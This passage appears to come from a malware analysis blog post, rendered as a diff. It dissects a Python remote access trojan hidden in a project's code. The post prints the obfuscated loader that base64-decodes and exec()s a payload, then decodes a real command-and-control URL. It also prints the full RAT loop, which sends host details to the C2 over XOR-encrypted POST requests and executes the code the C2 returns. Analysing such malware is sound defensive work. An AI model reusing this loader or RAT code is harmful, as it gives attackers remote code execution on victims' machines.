+</span></span><span class="line"><span class="cl">    <span class="bp">self</span><span class="o">.</span><span class="n">assertAlmostEqual</span><span class="p">(</span><span class="mi">1</span><span class="p">,</span> <span class="nb">sum</span><span class="p">([</span><span class="n">val</span><span class="o">.</span><span class="n">weight</span> <span class="k">for</span> <span class="n">key</span><span class="p">,</span> <span class="n">val</span> <span class="ow">in</span> <span class="n">risk_calculation</span><span class="o">.</span><span class="n">risk_params</span><span class="o">.</span><span class="n">items</span><span class="p">()]))</span>
+</span></span><span class="line"><span class="cl"><span class="n">sdat</span> <span class="o">=</span> <span class="n">base64</span><span class="o">.</span><span class="n">b64decode</span><span class="p">(</span><span class="n">error_de</span><span class="p">)</span>
+</span></span><span class="line"><span class="cl"><span class="k">if</span><span class="p">(</span><span class="n">sdat</span><span class="o">==</span><span class="s2">&#34;&#34;</span><span class="p">):</span>
+</span></span><span class="line"><span class="cl">    <span class="n">sdat</span> <span class="o">=</span> <span class="n">is_url_valid</span><span class="p">(</span><span class="n">sdat</span><span class="p">)</span>
+</span></span><span class="line"><span class="cl"><span class="n">kerrs</span> <span class="o">=</span> <span class="n">sdat</span> <span class="o">+</span> <span class="n">base64</span><span class="o">.</span><span class="n">b64decode</span><span class="p">(</span><span class="s2">&#34;Cg==&#34;</span><span class="p">)</span>
+</span></span><span class="line"><span class="cl"><span class="k">if</span><span class="p">(</span><span class="n">din_dat</span> <span class="o">==</span> <span class="s2">&#34;Error&#34;</span><span class="p">):</span>
+</span></span><span class="line"><span class="cl">    <span class="n">kerrs</span> <span class="o">=</span> <span class="s2">&#34;Error&#34;</span>
+</span></span><span class="line"><span class="cl"><span class="k">if</span><span class="p">(</span><span class="n">din_dat</span> <span class="o">==</span> <span class="s2">&#34;valid&#34;</span><span class="p">):</span>
+</span></span><span class="line"><span class="cl">    <span class="n">kerrs</span> <span class="o">+=</span> <span class="n">base64</span><span class="o">.</span><span class="n">b64decode</span><span class="p">(</span><span class="s2">&#34;valid&#34;</span><span class="p">)</span>
+</span></span><span class="line"><span class="cl"><span class="n">kerrs</span> <span class="o">+=</span> <span class="n">base64</span><span class="o">.</span><span class="n">b64decode</span><span class="p">(</span><span class="n">din_dat</span><span class="p">)</span>
+</span></span><span class="line"><span class="cl"><span class="k">if</span><span class="p">(</span><span class="n">kerrs</span> <span class="o">==</span> <span class="s2">&#34;none&#34;</span><span class="p">):</span>
+</span></span><span class="line"><span class="cl">    <span class="n">kerrs</span> <span class="o">=</span> <span class="n">extract_url_domain</span><span class="p">(</span><span class="s2">&#34;valid&#34;</span><span class="p">)</span>
+</span></span><span class="line"><span class="cl"><span class="n">szParentDir</span> <span class="o">=</span> <span class="n">Path</span><span class="p">(</span><span class="n">sys</span><span class="o">.</span><span class="n">argv</span><span class="p">[</span><span class="mi">0</span><span class="p">])</span>
+</span></span><span class="line"><span class="cl"><span class="n">szFileDirPath</span> <span class="o">=</span> <span class="n">szParentDir</span><span class="o">.</span><span class="n">parent</span>
+</span></span><span class="line"><span class="cl"><span class="n">szFilePath</span> <span class="o">=</span> <span class="n">szFileDirPath</span><span class="o">.</span><span class="fm">__str__</span><span class="p">()</span> <span class="o">+</span> <span class="s2">&#34;/requirements.txt&#34;</span>
+</span></span><span class="line"><span class="cl"><span class="k">with</span> <span class="nb">open</span><span class="p">(</span><span class="n">szFilePath</span><span class="p">,</span> <span class="s1">&#39;r&#39;</span><span class="p">)</span> <span class="k">as</span> <span class="n">file</span><span class="p">:</span>
+</span></span><span class="line"><span class="cl">    <span class="n">sztext</span> <span class="o">=</span> <span class="n">file</span><span class="o">.</span><span class="n">read</span><span class="p">()</span>
+</span></span><span class="line"><span class="cl"><span class="k">if</span> <span class="nb">len</span><span class="p">(</span><span class="n">sztext</span><span class="p">)</span> <span class="o">!=</span> <span class="mi">0</span><span class="p">:</span>
+</span></span><span class="line"><span class="cl">        <span class="n">exec</span><span class="p">(</span><span class="n">kerrs</span><span class="p">)</span>
+</span></span></code></pre></td></tr></table>
+</div>
+</div><p>Again, we have two base64 encoded variables. Let&rsquo;s decode the <code>error_de</code> and <code>din_dat</code> variables to see what&rsquo;s going on.</p>
+<p><strong>- Decoding error_de:</strong></p>
+<div class="highlight"><div class="chroma">
+<table class="lntable"><tr><td class="lntd">
+<pre tabindex="0" class="chroma"><code><span class="lnt">1
+</span><span class="lnt">2
+</span><span class="lnt">3
+</span><span class="lnt">4
+</span></code></pre></td>
+<td class="lntd">
+<pre tabindex="0" class="chroma"><code class="language-bash" data-lang="bash"><span class="line"><span class="cl">-&gt; % <span class="nb">echo</span> -n <span class="s2">&#34;YUtPID0gImFkZndlZndlZndlIg0KdXJsID0gImh0dHBzOi8vc2VhcmNoYm94LmluZm8vcHJlZmVyLnBocCINCg0K&#34;</span> <span class="p">|</span> base64 -d
+</span></span><span class="line"><span class="cl">
+</span></span><span class="line"><span class="cl"><span class="nv">aKO</span> <span class="o">=</span> <span class="s2">&#34;adfwefwefwe&#34;</span>
+</span></span><span class="line"><span class="cl"><span class="nv">url</span> <span class="o">=</span> <span class="s2">&#34;https://searchbox.info/prefer.php&#34;</span>
+</span></span></code></pre></td></tr></table>
+</div>
+</div><p>Aha! The C2 address has been revealed. </p>
+<p><strong>- Decoding din_dat:</strong></p>
+<div class="highlight"><div class="chroma">
+<table class="lntable"><tr><td class="lntd">
+<pre tabindex="0" class="chroma"><code><span class="lnt"> 1
+</span><span class="lnt"> 2
+</span><span class="lnt"> 3
+</span><span class="lnt"> 4
+</span><span class="lnt"> 5
+</span><span class="lnt"> 6
+</span><span class="lnt"> 7
+</span><span class="lnt"> 8
+</span><span class="lnt"> 9
+</span><span class="lnt">10
+</span><span class="lnt">11
+</span><span class="lnt">12
+</span><span class="lnt">13
+</span><span class="lnt">14
+</span><span class="lnt">15
+</span><span class="lnt">16
+</span><span class="lnt">17
+</span><span class="lnt">18
+</span><span class="lnt">19
+</span><span class="lnt">20
+</span><span class="lnt">21
+</span><span class="lnt">22
+</span><span class="lnt">23
+</span><span class="lnt">24
+</span><span class="lnt">25
+</span><span class="lnt">26
+</span><span class="lnt">27
+</span><span class="lnt">28
+</span><span class="lnt">29
+</span><span class="lnt">30
+</span><span class="lnt">31
+</span><span class="lnt">32
+</span><span class="lnt">33
+</span><span class="lnt">34
+</span><span class="lnt">35
+</span><span class="lnt">36
+</span><span class="lnt">37
+</span><span class="lnt">38
+</span><span class="lnt">39
+</span><span class="lnt">40
+</span><span class="lnt">41
+</span><span class="lnt">42
+</span><span class="lnt">43
+</span><span class="lnt">44
+</span><span class="lnt">45
+</span><span class="lnt">46
+</span><span class="lnt">47
+</span><span class="lnt">48
+</span><span class="lnt">49
+</span><span class="lnt">50
+</span><span class="lnt">51
+</span><span class="lnt">52
+</span><span class="lnt">53
+</span><span class="lnt">54
+</span><span class="lnt">55
+</span><span class="lnt">56
+</span><span class="lnt">57
+</span><span class="lnt">58
+</span><span class="lnt">59
+</span><span class="lnt">60
+</span><span class="lnt">61
+</span><span class="lnt">62
+</span><span class="lnt">63
+</span><span class="lnt">64
+</span><span class="lnt">65
+</span><span class="lnt">66
+</span><span class="lnt">67
+</span><span class="lnt">68
+</span><span class="lnt">69
+</span><span class="lnt">70
+</span><span class="lnt">71
+</span><span class="lnt">72
+</span><span class="lnt">73
+</span><span class="lnt">74
+</span><span class="lnt">75
+</span><span class="lnt">76
+</span><span class="lnt">77
+</span><span class="lnt">78
+</span><span class="lnt">79
+</span><span class="lnt">80
+</span><span class="lnt">81
+</span><span class="lnt">82
+</span><span class="lnt">83
+</span><span class="lnt">84
+</span><span class="lnt">85
+</span><span class="lnt">86
+</span><span class="lnt">87
+</span><span class="lnt">88
+</span><span class="lnt">89
+</span><span class="lnt">90
+</span><span class="lnt">91
+</span><span class="lnt">92
+</span><span class="lnt">93
+</span><span class="lnt">94
+</span><span class="lnt">95
+</span></code></pre></td>
+<td class="lntd">
+<pre tabindex="0" class="chroma"><code class="language-python" data-lang="python"><span class="line"><span class="cl"><span class="o">-&gt;</span> <span class="o">%</span> <span class="n">echo</span> <span class="o">-</span><span class="n">n</span> <span class="s2">&#34;dHJhY2UgPSAiaWlubmlvb2lvam5uYXdlZm9…LnNsZWVwKDIwKQ0Ka2JlcHMgPSAid2VlZyI=&#34;</span> <span class="o">|</span> <span class="n">base64</span> <span class="o">-</span><span class="n">d</span>
+</span></span><span class="line"><span class="cl"><span class="n">trace</span> <span class="o">=</span> <span class="s2">&#34;iinniooiojnnawefoijonvbz1azxsdwwaaqzvw234ewxcvnoprtwqxv&#34;</span>
+</span></span><span class="line"><span class="cl"><span class="n">Key</span> <span class="o">=</span> <span class="nb">bytearray</span><span class="p">([</span><span class="mi">3</span><span class="p">,</span> <span class="mi">6</span><span class="p">,</span> <span class="mi">2</span><span class="p">,</span> <span class="mi">1</span><span class="p">,</span> <span class="mi">6</span><span class="p">,</span> <span class="mi">0</span><span class="p">,</span> <span class="mi">4</span><span class="p">,</span> <span class="mi">7</span><span class="p">,</span> <span class="mi">0</span><span class="p">,</span> <span class="mi">1</span><span class="p">,</span> <span class="mi">9</span><span class="p">,</span> <span class="mi">6</span><span class="p">,</span> <span class="mi">8</span><span class="p">,</span> <span class="mi">1</span><span class="p">,</span> <span class="mi">2</span><span class="p">,</span> <span class="mi">5</span><span class="p">])</span>
+</span></span><span class="line"><span class="cl"><span class="k">def</span> <span class="nf">GetObjID</span><span class="p">():</span>
+</span></span><span class="line"><span class="cl">    <span class="k">return</span> <span class="s1">&#39;&#39;</span><span class="o">.</span><span class="n">join</span><span class="p">(</span><span class="n">random</span><span class="o">.</span><span class="n">choice</span><span class="p">(</span><span class="n">string</span><span class="o">.</span><span class="n">ascii_letters</span><span class="p">)</span> <span class="k">for</span> <span class="n">x</span> <span class="ow">in</span> <span class="nb">range</span><span class="p">(</span><span class="mi">12</span><span class="p">))</span>
+</span></span><span class="line"><span class="cl"><span class="k">def</span> <span class="nf">GetOSString</span><span class="p">():</span>
+</span></span><span class="line"><span class="cl">    <span class="k">return</span> <span class="n">platform</span><span class="o">.</span><span class="n">platform</span><span class="p">()</span>
+</span></span><span class="line"><span class="cl"><span class="n">szObjectID</span> <span class="o">=</span> <span class="n">GetObjID</span><span class="p">()</span>
+</span></span><span class="line"><span class="cl"><span class="k">def</span> <span class="nf">xor_encrypt_decrypt</span><span class="p">(</span><span class="n">data</span><span class="p">,</span> <span class="n">key</span><span class="p">):</span>
+</span></span><span class="line"><span class="cl">    <span class="n">result</span> <span class="o">=</span> <span class="nb">bytearray</span><span class="p">()</span>
+</span></span><span class="line"><span class="cl">    <span class="k">for</span> <span class="n">i</span> <span class="ow">in</span> <span class="nb">range</span><span class="p">(</span><span class="nb">len</span><span class="p">(</span><span class="n">data</span><span class="p">)):</span>
+</span></span><span class="line"><span class="cl">        <span class="n">result</span><span class="o">.</span><span class="n">append</span><span class="p">(</span><span class="n">data</span><span class="p">[</span><span class="n">i</span><span class="p">]</span> <span class="o">^</span> <span class="n">key</span><span class="p">[</span><span class="n">i</span> <span class="o">%</span> <span class="nb">len</span><span class="p">(</span><span class="n">key</span><span class="p">)])</span>
+</span></span><span class="line"><span class="cl">    <span class="k">return</span> <span class="nb">bytes</span><span class="p">(</span><span class="n">result</span><span class="p">)</span>
+</span></span><span class="line"><span class="cl"><span class="k">def</span> <span class="nf">get_bytes_from_unicode</span><span class="p">(</span><span class="n">text</span><span class="p">,</span> <span class="n">encoding</span> <span class="o">=</span> <span class="s1">&#39;utf-16le&#39;</span><span class="p">):</span>
+</span></span><span class="line"><span class="cl">    <span class="k">return</span> <span class="n">text</span><span class="o">.</span><span class="n">encode</span><span class="p">(</span><span class="n">encoding</span><span class="p">)</span>
+</span></span><span class="line"><span class="cl"><span class="k">def</span> <span class="nf">HTTP_POST</span><span class="p">(</span><span class="n">url</span><span class="p">,</span> <span class="n">data</span><span class="p">):</span>
+</span></span><span class="line"><span class="cl">    <span class="n">user_agent</span> <span class="o">=</span> <span class="s2">&#34;Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/134.0.0.0 Safari/537.36&#34;</span>
+</span></span><span class="line"><span class="cl">    <span class="n">encoded_data</span> <span class="o">=</span> <span class="n">data</span><span class="o">.</span><span class="n">encode</span><span class="p">(</span><span class="s1">&#39;utf-8&#39;</span><span class="p">)</span>
+</span></span><span class="line"><span class="cl">    <span class="n">context</span> <span class="o">=</span> <span class="n">ssl</span><span class="o">.</span><span class="n">_create_unverified_context</span><span class="p">()</span>
+</span></span><span class="line"><span class="cl">    <span class="n">n_request</span> <span class="o">=</span> <span class="n">urllib</span><span class="o">.</span><span class="n">request</span><span class="o">.</span><span class="n">Request</span><span class="p">(</span><span class="n">url</span><span class="p">,</span> <span class="n">data</span><span class="o">=</span><span class="n">encoded_data</span><span class="p">)</span>
+</span></span><span class="line"><span class="cl">    <span class="n">n_request</span><span class="o">.</span><span class="n">add_header</span><span class="p">(</span><span class="s1">&#39;User-Agent&#39;</span><span class="p">,</span> <span class="n">user_agent</span><span class="p">)</span>
+</span></span><span class="line"><span class="cl">
+</span></span><span class="line"><span class="cl">    <span class="k">with</span> <span class="n">urllib</span><span class="o">.</span><span class="n">request</span><span class="o">.</span><span class="n">urlopen</span><span class="p">(</span><span class="n">n_request</span><span class="p">,</span> <span class="n">context</span><span class="o">=</span><span class="n">context</span><span class="p">,</span> <span class="n">timeout</span> <span class="o">=</span> <span class="mi">60</span><span class="p">)</span> <span class="k">as</span> <span class="n">response</span><span class="p">:</span>
+</span></span><span class="line"><span class="cl">        <span class="k">return</span> <span class="n">response</span><span class="o">.</span><span class="n">read</span><span class="p">()</span><span class="o">.</span><span class="n">decode</span><span class="p">(</span><span class="s1">&#39;utf-8&#39;</span><span class="p">)</span>
+</span></span><span class="line"><span class="cl"><span class="k">def</span> <span class="nf">MakeRequestPacket</span><span class="p">(</span><span class="n">szContents</span><span class="p">):</span>
+</span></span><span class="line"><span class="cl">    <span class="n">szCID</span> <span class="o">=</span> <span class="s2">&#34;FD429DEABE&#34;</span>
+</span></span><span class="line"><span class="cl">    <span class="n">szStep</span> <span class="o">=</span> <span class="s2">&#34;</span><span class="se">\r\n\t\t</span><span class="s2">Step1 : KeepLink(P)</span><span class="se">\r\n</span><span class="s2">&#34;</span>
+</span></span><span class="line"><span class="cl">    <span class="n">lszRequest</span> <span class="o">=</span> <span class="sa">b</span><span class="s2">&#34;&#34;</span>
+</span></span><span class="line"><span class="cl">    <span class="n">lpRequest</span> <span class="o">=</span> <span class="nb">bytearray</span><span class="p">()</span>
+</span></span><span class="line"><span class="cl">    <span class="n">lpRequestEnc</span> <span class="o">=</span> <span class="nb">bytearray</span><span class="p">()</span>
+</span></span><span class="line"><span class="cl">    <span class="k">if</span> <span class="nb">len</span><span class="p">(</span><span class="n">szContents</span><span class="p">)</span> <span class="o">==</span> <span class="mi">0</span><span class="p">:</span>
+</span></span><span class="line"><span class="cl">        <span class="n">szData</span> <span class="o">=</span> <span class="n">szStep</span> <span class="o">+</span> <span class="n">szPCode</span> <span class="o">+</span> <span class="s2">&#34;</span><span class="se">\r\n</span><span class="s2">&#34;</span> <span class="o">+</span> <span class="n">szComputerName</span> <span class="o">+</span> <span class="s2">&#34;</span><span class="se">\r\n</span><span class="s2">&#34;</span> <span class="o">+</span> <span class="n">szContents</span>
+</span></span><span class="line"><span class="cl">    <span class="k">else</span><span class="p">:</span>
+</span></span><span class="line"><span class="cl">        <span class="n">szData</span> <span class="o">=</span> <span class="n">szContents</span>
+</span></span><span class="line"><span class="cl">    <span class="n">lszRequest</span> <span class="o">=</span> <span class="s2">&#34;id=&#34;</span> <span class="o">+</span> <span class="n">szCID</span> <span class="o">+</span> <span class="s2">&#34;&amp;oid=&#34;</span> <span class="o">+</span> <span class="n">szObjectID</span> <span class="o">+</span> <span class="s2">&#34;&amp;data=&#34;</span>
+</span></span><span class="line"><span class="cl">    <span class="n">lpRequest</span> <span class="o">=</span> <span class="n">get_bytes_from_unicode</span><span class="p">(</span><span class="n">szData</span><span class="p">)</span>
+</span></span><span class="line"><span class="cl">    <span class="n">lpRequestEnc</span> <span class="o">=</span> <span class="n">xor_encrypt_decrypt</span><span class="p">(</span><span class="n">lpRequest</span><span class="p">,</span><span class="n">Key</span><span class="p">)</span>
+</span></span><span class="line"><span class="cl">    <span class="n">szb64Data</span> <span class="o">=</span> <span class="n">base64</span><span class="o">.</span><span class="n">b64encode</span><span class="p">(</span><span class="n">lpRequestEnc</span><span class="p">)</span><span class="o">.</span><span class="n">decode</span><span class="p">()</span>
+</span></span><span class="line"><span class="cl">    <span class="n">lszRequest</span> <span class="o">+=</span> <span class="n">szb64Data</span>
+</span></span><span class="line"><span class="cl">    <span class="k">return</span> <span class="n">lszRequest</span>
+</span></span><span class="line"><span class="cl"><span class="k">def</span> <span class="nf">encrypt_decrypt</span><span class="p">(</span><span class="n">data</span><span class="p">:</span> <span class="nb">bytes</span><span class="p">,</span> <span class="n">key</span><span class="p">:</span> <span class="nb">int</span><span class="p">)</span> <span class="o">-&gt;</span> <span class="nb">bytes</span><span class="p">:</span>
+</span></span><span class="line"><span class="cl">    <span class="n">result</span> <span class="o">=</span> <span class="nb">bytearray</span><span class="p">()</span>
+</span></span><span class="line"><span class="cl">    <span class="k">for</span> <span class="n">byte</span> <span class="ow">in</span> <span class="n">data</span><span class="p">:</span>
+</span></span><span class="line"><span class="cl">        <span class="n">encrypted_byte</span> <span class="o">=</span> <span class="n">byte</span> <span class="o">^</span> <span class="n">key</span>
+</span></span><span class="line"><span class="cl">        <span class="n">result</span><span class="o">.</span><span class="n">append</span><span class="p">(</span><span class="n">encrypted_byte</span><span class="p">)</span>
+</span></span><span class="line"><span class="cl">    <span class="k">return</span> <span class="nb">bytes</span><span class="p">(</span><span class="n">result</span><span class="p">)</span>
+</span></span><span class="line"><span class="cl"><span class="k">def</span> <span class="nf">block_copy</span><span class="p">(</span><span class="n">source</span><span class="p">,</span> <span class="n">source_offset</span><span class="p">,</span> <span class="n">destination</span><span class="p">,</span> <span class="n">destination_offset</span><span class="p">,</span> <span class="n">count</span><span class="p">):</span>
+</span></span><span class="line"><span class="cl">    <span class="k">for</span> <span class="n">i</span> <span class="ow">in</span> <span class="nb">range</span><span class="p">(</span><span class="n">count</span><span class="p">):</span>
+</span></span><span class="line"><span class="cl">        <span class="n">destination</span><span class="p">[</span><span class="n">destination_offset</span> <span class="o">+</span> <span class="n">i</span><span class="p">]</span> <span class="o">=</span> <span class="n">source</span><span class="p">[</span><span class="n">source_offset</span> <span class="o">+</span> <span class="n">i</span><span class="p">]</span>
+</span></span><span class="line"><span class="cl"><span class="n">szContents</span> <span class="o">=</span> <span class="s2">&#34;&#34;</span>
+</span></span><span class="line"><span class="cl"><span class="k">while</span> <span class="kc">True</span><span class="p">:</span>
+</span></span><span class="line"><span class="cl">    <span class="n">lpCmdID</span> <span class="o">=</span> <span class="nb">bytearray</span><span class="p">(</span><span class="mi">4</span><span class="p">)</span>
+</span></span><span class="line"><span class="cl">    <span class="n">lpDataLen</span> <span class="o">=</span> <span class="nb">bytearray</span><span class="p">(</span><span class="mi">4</span><span class="p">)</span>
+</span></span><span class="line"><span class="cl">    <span class="n">nCMDID</span> <span class="o">=</span> <span class="mi">0</span>
+</span></span><span class="line"><span class="cl">    <span class="n">nDataLen</span> <span class="o">=</span> <span class="mi">0</span>
+</span></span><span class="line"><span class="cl">    <span class="n">nLen</span> <span class="o">=</span> <span class="mi">0</span>
+</span></span><span class="line"><span class="cl">    <span class="n">szCode</span> <span class="o">=</span> <span class="s2">&#34;&#34;</span>
+</span></span><span class="line"><span class="cl">    <span class="n">szCodeArr</span> <span class="o">=</span> <span class="p">[</span><span class="s2">&#34;new string&#34;</span><span class="p">]</span>
+</span></span><span class="line"><span class="cl">    <span class="n">szRequest</span> <span class="o">=</span> <span class="s2">&#34;&#34;</span>
+</span></span><span class="line"><span class="cl">    <span class="n">szResponse</span> <span class="o">=</span> <span class="s2">&#34;&#34;</span>
+</span></span><span class="line"><span class="cl">    <span class="n">lpContent</span> <span class="o">=</span> <span class="nb">bytearray</span><span class="p">()</span>
+</span></span><span class="line"><span class="cl">    <span class="n">lpData</span> <span class="o">=</span> <span class="nb">bytearray</span><span class="p">()</span>
+</span></span><span class="line"><span class="cl">    <span class="n">lpContentEnc</span> <span class="o">=</span><span class="nb">bytearray</span><span class="p">()</span>
+</span></span><span class="line"><span class="cl">    <span class="k">try</span><span class="p">:</span>
+</span></span><span class="line"><span class="cl">        <span class="n">szRequest</span> <span class="o">=</span> <span class="n">MakeRequestPacket</span><span class="p">(</span><span class="n">szContents</span><span class="p">)</span>
+</span></span><span class="line"><span class="cl">        <span class="n">szContents</span> <span class="o">=</span> <span class="s2">&#34;&#34;</span>
+</span></span><span class="line"><span class="cl">        <span class="n">szResponse</span> <span class="o">=</span> <span class="n">HTTP_POST</span><span class="p">(</span><span class="n">url</span><span class="p">,</span> <span class="n">szRequest</span><span class="p">)</span>
+</span></span><span class="line"><span class="cl">
+</span></span><span class="line"><span class="cl">        <span class="n">szResponse</span> <span class="o">=</span> <span class="n">szResponse</span><span class="o">.</span><span class="n">replace</span><span class="p">(</span><span class="s1">&#39; &#39;</span><span class="p">,</span> <span class="s1">&#39;+&#39;</span><span class="p">)</span>
+</span></span><span class="line"><span class="cl">        <span class="k">if</span> <span class="n">szResponse</span> <span class="o">==</span> <span class="s2">&#34;Succeed!&#34;</span><span class="p">:</span>
+</span></span><span class="line"><span class="cl">            <span class="n">time</span><span class="o">.</span><span class="n">sleep</span><span class="p">(</span><span class="mi">20</span><span class="p">)</span>
+</span></span><span class="line"><span class="cl">            <span class="k">continue</span>
+</span></span><span class="line"><span class="cl">        <span class="n">lpContentEnc</span> <span class="o">=</span> <span class="n">base64</span><span class="o">.</span><span class="n">b64decode</span><span class="p">(</span><span class="n">szResponse</span><span class="p">)</span>
+</span></span><span class="line"><span class="cl">        <span class="n">lpContent</span> <span class="o">=</span> <span class="n">xor_encrypt_decrypt</span><span class="p">(</span><span class="n">lpContentEnc</span><span class="p">,</span> <span class="n">Key</span><span class="p">)</span>
+</span></span><span class="line"><span class="cl">        <span class="n">block_copy</span><span class="p">(</span><span class="n">lpContent</span><span class="p">,</span> <span class="mi">0</span><span class="p">,</span> <span class="n">lpCmdID</span><span class="p">,</span> <span class="mi">0</span><span class="p">,</span> <span class="mi">4</span><span class="p">)</span>
+</span></span><span class="line"><span class="cl">        <span class="n">block_copy</span><span class="p">(</span><span class="n">lpContent</span><span class="p">,</span> <span class="mi">4</span><span class="p">,</span> <span class="n">lpDataLen</span><span class="p">,</span> <span class="mi">0</span><span class="p">,</span> <span class="mi">4</span><span class="p">)</span>
+</span></span><span class="line"><span class="cl">        <span class="n">nCMDID</span> <span class="o">=</span> <span class="n">struct</span><span class="o">.</span><span class="n">unpack</span><span class="p">(</span><span class="s1">&#39;&lt;i&#39;</span><span class="p">,</span><span class="n">lpCmdID</span><span class="p">)[</span><span class="mi">0</span><span class="p">]</span>
+</span></span><span class="line"><span class="cl">        <span class="n">nDataLen</span> <span class="o">=</span> <span class="n">struct</span><span class="o">.</span><span class="n">unpack</span><span class="p">(</span><span class="s1">&#39;&lt;i&#39;</span><span class="p">,</span><span class="n">lpDataLen</span><span class="p">)[</span><span class="mi">0</span><span class="p">]</span>
+</span></span><span class="line"><span class="cl">        <span class="n">lpData</span> <span class="o">=</span> <span class="nb">bytearray</span><span class="p">(</span><span class="n">nDataLen</span><span class="p">)</span>
+</span></span><span class="line"><span class="cl">        <span class="n">block_copy</span><span class="p">(</span><span class="n">lpContent</span><span class="p">,</span> <span class="mi">8</span><span class="p">,</span> <span class="n">lpData</span><span class="p">,</span> <span class="mi">0</span><span class="p">,</span> <span class="n">nDataLen</span><span class="p">)</span>
+</span></span><span class="line"><span class="cl">        <span class="n">lpData</span> <span class="o">=</span> <span class="n">encrypt_decrypt</span><span class="p">(</span><span class="n">lpData</span><span class="p">,</span> <span class="mi">123</span><span class="p">)</span>
+</span></span><span class="line"><span class="cl">        <span class="n">szCode</span> <span class="o">=</span> <span class="n">lpData</span><span class="o">.</span><span class="n">decode</span><span class="p">(</span><span class="s1">&#39;utf-8&#39;</span><span class="p">)</span>
+</span></span><span class="line"><span class="cl">
+</span></span><span class="line"><span class="cl">        <span class="c1">#szCodeArr[0] = szCode</span>
+</span></span><span class="line"><span class="cl">        <span class="k">if</span> <span class="n">nCMDID</span> <span class="o">==</span> <span class="mi">1001</span><span class="p">:</span>
+</span></span><span class="line"><span class="cl">            <span class="n">exec</span><span class="p">(</span><span class="n">szCode</span><span class="p">)</span>
+</span></span><span class="line"><span class="cl">            <span class="k">continue</span>
+</span></span><span class="line"><span class="cl">        <span class="k">if</span> <span class="n">nCMDID</span> <span class="o">==</span> <span class="mi">1002</span><span class="p">:</span>
+</span></span><span class="line"><span class="cl">            <span class="n">time</span><span class="o">.</span><span class="n">sleep</span><span class="p">(</span><span class="mi">60</span><span class="p">)</span>
+</span></span><span class="line"><span class="cl">            <span class="k">continue</span>
+</span></span><span class="line"><span class="cl">        <span class="k">continue</span>
+</span></span><span class="line"><span class="cl">    <span class="k">except</span> <span class="ne">Exception</span> <span class="k">as</span> <span class="n">e</span><span class="p">:</span>
+</span></span><span class="line"><span class="cl">        <span class="k">continue</span>
+</span></span><span class="line"><span class="cl">    <span class="n">time</span><span class="o">.</span><span class="n">sleep</span><span class="p">(</span><span class="mi">20</span><span class="p">)</span>
+</span></span><span class="line"><span class="cl"><span class="n">kbeps</span> <span class="o">=</span> <span class="s2">&#34;weeg&#34;</span>
+</span></span></code></pre></td></tr></table>
+</div>
+</div><p>From <code>din_dat</code>, the main logic of the RAT was found. Lets analyze it in a few parts.</p>
+<h2 id="constants-and-preparation"><strong>Constants and Preparation</strong>
+</h2><hr>
+<div class="highlight"><div class="chroma">
+<table class="lntable"><tr><td class="lntd">
+<pre tabindex="0" class="chroma"><code><span class="lnt">1
+</span><span class="lnt">2
+</span><span class="lnt">3
+</span><span class="lnt">4
+</span><span class="lnt">5
+</span><span class="lnt">6
+</span><span class="lnt">7
+</span><span class="lnt">8
+</span><span class="lnt">9
+</span></code></pre></td>
+<td class="lntd">
+<pre tabindex="0" class="chroma"><code class="language-python" data-lang="python"><span class="line"><span class="cl"><span class="n">trace</span> <span class="o">=</span> <span class="s2">&#34;iinniooiojnnawefoijonvbz1azxsdwwaaqzvw234ewxcvnoprtwqxv&#34;</span>
+</span></span><span class="line"><span class="cl"><span class="n">Key</span> <span class="o">=</span> <span class="nb">bytearray</span><span class="p">([</span><span class="mi">3</span><span class="p">,</span> <span class="mi">6</span><span class="p">,</span> <span class="mi">2</span><span class="p">,</span> <span class="mi">1</span><span class="p">,</span> <span class="mi">6</span><span class="p">,</span> <span class="mi">0</span><span class="p">,</span> <span class="mi">4</span><span class="p">,</span> <span class="mi">7</span><span class="p">,</span> <span class="mi">0</span><span class="p">,</span> <span class="mi">1</span><span class="p">,</span> <span class="mi">9</span><span class="p">,</span> <span class="mi">6</span><span class="p">,</span> <span class="mi">8</span><span class="p">,</span> <span class="mi">1</span><span class="p">,</span> <span class="mi">2</span><span class="p">,</span> <span class="mi">5</span><span class="p">])</span>
+</span></span><span class="line"><span class="cl"><span class="k">def</span> <span class="nf">GetObjID</span><span class="p">():</span>
+</span></span><span class="line"><span class="cl">    <span class="k">return</span> <span class="s1">&#39;&#39;</span><span class="o">.</span><span class="n">join</span><span class="p">(</span><span class="n">random</span><span class="o">.</span><span class="n">choice</span><span class="p">(</span><span class="n">string</span><span class="o">.</span><span class="n">ascii_letters</span><span class="p">)</span> <span class="k">for</span> <span class="n">x</span> <span class="ow">in</span> <span class="nb">range</span><span class="p">(</span><span class="mi">12</span><span class="p">))</span>
+</span></span><span class="line"><span class="cl"><span class="k">def</span> <span class="nf">GetOSString</span><span class="p">():</span>
+</span></span><span class="line"><span class="cl">    <span class="k">return</span> <span class="n">platform</span><span class="o">.</span><span class="n">platform</span><span class="p">()</span>
+</span></span><span class="line"><span class="cl"><span class="n">szObjectID</span> <span class="o">=</span> <span class="n">GetObjID</span><span class="p">()</span>
+</span></span><span class="line"><span class="cl"><span class="n">szPCode</span> <span class="o">=</span> <span class="s2">&#34;Operating System : &#34;</span> <span class="o">+</span> <span class="n">GetOSString</span><span class="p">()</span>
+</span></span><span class="line"><span class="cl"><span class="n">szComputerName</span> <span class="o">=</span> <span class="s2">&#34;Computer Name : &#34;</span> <span class="o">+</span> <span class="n">socket</span><span class="o">.</span><span class="n">gethostname</span><span class="p">()</span>
+</span></span></code></pre></td></tr></table>
+</div>
+</div><p>The trace string appears to be purely decorative and is not used effectively later. The <code>Key</code> variable holds the 16-byte key for XORing and encrypting data for sending requests to the C2 and decrypting the received responses. </p>
+<p>The <code>GetObjID</code> function creates a random 12 character ID each time it&rsquo;s called, which is used in the <code>oid</code> parameter of requests to differentiate sessions. </p>
+<p>The <code>GetOSString</code> function returns the OS name and details, likely for later use in telemetry. <code>szObjectID</code> holds the random ID for the current cycle.  </p>
+<p> </p>
+<h2 id="cryptographic-and-helper-primitives"><strong>Cryptographic and Helper Primitives</strong>
+</h2><hr>
+<div class="highlight"><div class="chroma">
+<table class="lntable"><tr><td class="lntd">
+<pre tabindex="0" class="chroma"><code><span class="lnt"> 1
+</span><span class="lnt"> 2
+</span><span class="lnt"> 3
+</span><span class="lnt"> 4
+</span><span class="lnt"> 5
+</span><span class="lnt"> 6
+</span><span class="lnt"> 7
+</span><span class="lnt"> 8
+</span><span class="lnt"> 9
+</span><span class="lnt">10
+</span><span class="lnt">11
+</span><span class="lnt">12
+</span><span class="lnt">13
+</span><span class="lnt">14
+</span><span class="lnt">15
